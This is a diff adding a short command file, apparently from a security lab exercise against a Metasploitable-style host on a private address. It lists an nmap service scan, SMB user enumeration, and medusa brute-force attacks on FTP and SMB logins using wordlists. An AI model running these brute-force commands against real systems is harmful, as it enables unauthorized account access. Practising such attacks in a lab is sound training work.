@@ -1,0 +1,17 @@
+
+---
+
+# scripts/comandos.txt
+
+```bash
+# Scan inicial
+nmap -sV 192.168.56.102
+
+# FTP brute force
+medusa -h 192.168.56.102 -u msfadmin -P wordlists/senhas.txt -M ftp
+
+# SMB enum
+nmap -p 445 --script smb-enum-users 192.168.56.102
+
+# SMB brute force
+medusa -h 192.168.56.102 -U wordlists/usuarios.txt -P wordlists/senhas.txt -M smbnt
